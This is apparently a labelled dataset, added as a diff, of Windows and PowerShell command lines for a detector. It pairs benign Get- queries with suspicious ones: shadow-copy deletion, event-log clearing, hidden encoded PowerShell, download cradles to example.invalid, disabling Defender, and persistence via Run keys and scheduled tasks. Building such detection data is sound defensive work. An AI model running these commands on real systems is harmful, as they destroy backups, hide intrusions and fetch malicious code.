@@ -1,0 +1,41 @@
+command,label
+Get-Service,benign
+Get-Process,benign
+Get-ChildItem Env:,benign
+Get-Date,benign
+Get-ComputerInfo,benign
+Get-WinEvent -LogName System -MaxEvents 10,benign
+Get-LocalUser,benign
+Get-NetTCPConnection,benign
+Get-FileHash .\report.txt,benign
+Get-Content .\notes.txt,benign
+Get-ChildItem C:\Logs -File,benign
+Get-Service | Where-Object {$_.Status -eq 'Running'},benign
+Get-Process | Sort-Object CPU -Descending,benign
+Test-Path C:\Temp\sample.txt,benign
+Resolve-DnsName example.com,benign
+Get-EventLog -LogName Application -Newest 20,benign
+Get-AuthenticodeSignature .\tool.ps1,benign
+Get-ExecutionPolicy -List,benign
+Get-ScheduledTask,benign
+Get-CimInstance Win32_OperatingSystem,benign
+vssadmin.exe delete shadows /all /quiet,suspicious
+wevtutil.exe cl Security,suspicious
+powershell.exe -EncodedCommand SQBFAFgA,suspicious
+powershell.exe -ExecutionPolicy Bypass,suspicious
+powershell.exe -WindowStyle Hidden,suspicious
+(New-Object Net.WebClient).DownloadString('http://example.invalid/a'),suspicious
+Invoke-WebRequest http://example.invalid/sample.ps1,suspicious
+Start-BitsTransfer -Source http://example.invalid/sample -Destination .\sample,suspicious
+Remove-Item C:\Windows\System32\sample.tmp -Recurse,suspicious
+Clear-EventLog -LogName Security,suspicious
+wmic shadowcopy delete,suspicious
+powershell.exe -nop -w hidden -enc AAAA,suspicious
+Invoke-Expression $text,suspicious
+Start-Process powershell.exe -WindowStyle Hidden,suspicious
+Remove-Item C:\Temp\*.locked -Recurse,suspicious
+Get-ChildItem C:\Temp -Recurse | Remove-Item,suspicious
+reg.exe add HKCU\Software\Demo /v Run /t REG_SZ,suspicious
+Set-MpPreference -DisableRealtimeMonitoring $true,suspicious
+schtasks.exe /create /sc minute /tn Demo /tr demo.exe,suspicious
+certutil.exe -urlcache -split -f http://example.invalid/file,suspicious
